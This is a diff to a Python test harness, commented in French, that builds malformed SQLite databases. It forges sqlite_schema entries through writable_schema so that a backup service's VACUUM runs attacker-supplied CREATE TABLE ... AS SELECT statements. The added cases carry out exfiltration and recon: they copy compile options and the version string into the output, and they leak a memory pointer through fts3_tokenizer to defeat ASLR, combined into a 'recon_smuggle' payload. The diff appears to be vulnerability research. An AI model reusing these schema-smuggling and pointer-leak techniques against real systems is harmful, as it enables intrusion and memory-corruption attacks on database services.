@@ -43,7 +43,12 @@ def run(binary, args, db=None, env=None):
 
 
 def build(path, fake_rows, extra_normal=None):
-    """fake_rows : [(name, sql, rootpage)] — une vue homonyme est créée pour chacune."""
+    """fake_rows : [(name, sql, rootpage)] ou [(name, sql, rootpage, ncols)].
+
+    Une vue homonyme est créée pour chaque ligne, avec ncols colonnes
+    (défaut 1) — le nombre de colonnes de la vue doit correspondre à la
+    sortie du SELECT falsifié, sinon le VACUUM échoue (« has N columns »).
+    """
     if os.path.exists(path):
         os.unlink(path)
     db = __import__("sqlite3").connect(path)
@@ -58,10 +63,13 @@ def build(path, fake_rows, extra_normal=None):
     db.execute("INSERT INTO victim VALUES (1)")
     for stmt in (extra_normal or []):
         db.execute(stmt)
-    for name, _sql, _rp in fake_rows:
-        db.execute(f"CREATE VIEW {name} AS SELECT 1 AS z")
+    for row in fake_rows:
+        name, nc = row[0], (row[3] if len(row) > 3 else 1)
+        cols = ", ".join(f"NULL AS c{i}" for i in range(nc))
+        db.execute(f"CREATE VIEW {name} AS SELECT {cols}")
     db.execute("PRAGMA writable_schema=ON")
-    for name, sql, rp in fake_rows:
+    for row in fake_rows:
+        name, sql, rp = row[0], row[1], row[2]
         db.execute(
             "INSERT INTO sqlite_schema(type,name,tbl_name,rootpage,sql) "
             "VALUES('table',?,?,?,?)",
@@ -113,9 +121,9 @@ def main():
     rc, msg, out = vacuum(p)
     if rc == 0:
         rows = read_out(out, "SELECT v FROM pwn UNION ALL SELECT v FROM pwn2 ORDER BY v")
-        vals = sorted(v for (v,) in rows)
-        record("E1-multi-create", vals == [1, 1, 42, 43] or vals == [42, 43],
-               f"vals={vals}")
+        vals = sorted(v for (v,) in rows if v is not None)
+        record("E1-multi-create", vals == [42, 43],
+               f"vals={vals} (lignes NULL des vues partenaires filtrées)")
     else:
         record("E1-multi-create", False, msg[:100])
 
@@ -217,6 +225,49 @@ def main():
     record("E8-abort-with-partial-file", rc != 0,
            f"vacuum_rc={rc} partial_output={produced} — échec signalé (rc!=0) mais un "
            f"fichier partiel subsiste ; fallback backupd (ORIGINAL?) = question ouverte")
+
+    # E9 — canal d'exfiltration : pragma_compile_options materialisé dans la copie
+    p = os.path.join(WORK, "e9.db")
+    build(p, [
+        ("cfg", "CREATE TABLE IF NOT EXISTS cfg AS SELECT * FROM pragma_compile_options", 2, 1),
+        ("ver", "CREATE TABLE IF NOT EXISTS ver AS SELECT sqlite_version() AS v, sqlite_source_id() AS sid", 3, 2),
+    ])
+    rc, msg, out = vacuum(p)
+    if rc == 0:
+        opts = [o or "" for (o,) in read_out(out, "SELECT compile_options FROM cfg")]
+        ver = read_out(out, "SELECT v FROM ver")[0][0]
+        record("E9-exfil-compile-options", len(opts) > 10 and ver.startswith("3."),
+               f"rows={len(opts)} version={ver} (lecture = inspect_backup sur copie compactée)")
+    else:
+        record("E9-exfil-compile-options", False, msg[:100])
+
+    # E10 — leak d'adresse fts3_tokenizer materialisé (ASLR) dans la copie
+    p = os.path.join(WORK, "e10.db")
+    build(p, [
+        ("tk", "CREATE TABLE IF NOT EXISTS tk AS SELECT hex(fts3_tokenizer('simple')) AS ptr", 2, 1),
+    ])
+    rc, msg, out = vacuum(p)
+    if rc == 0:
+        rows = [r for (r,) in read_out(out, "SELECT ptr FROM tk") if r]
+        ok = len(rows) == 1 and len(rows[0]) >= 12
+        record("E10-exfil-tokenizer-leak", ok, f"ptr={rows} (valeur différente à chaque run = ASLR)")
+    else:
+        record("E10-exfil-tokenizer-leak", False,
+               msg[:100] + " — fonction absente si FTS3/TOKENIZER non compilés")
+
+    # E11 — payload de recon combiné (candidat appareil : lab/sqlite/recon_smuggle.db)
+    p = os.path.join(WORK, "e11.db")
+    build(p, [
+        ("cfg", "CREATE TABLE IF NOT EXISTS cfg AS SELECT * FROM pragma_compile_options", 2, 1),
+        ("tk", "CREATE TABLE IF NOT EXISTS tk AS SELECT hex(fts3_tokenizer('simple')) AS ptr, sqlite_version() AS v", 3, 2),
+    ])
+    rc, msg, out = vacuum(p)
+    if rc == 0:
+        n = len(read_out(out, "SELECT * FROM cfg"))
+        tk = [r for r in read_out(out, "SELECT ptr FROM tk") if r[0]]
+        record("E11-recon-combined", n > 10 and len(tk) == 1, f"cfg={n} tk={tk}")
+    else:
+        record("E11-recon-combined", False, msg[:100])
 
     print("# --- résumé ---")
     for name, ok, detail in results:
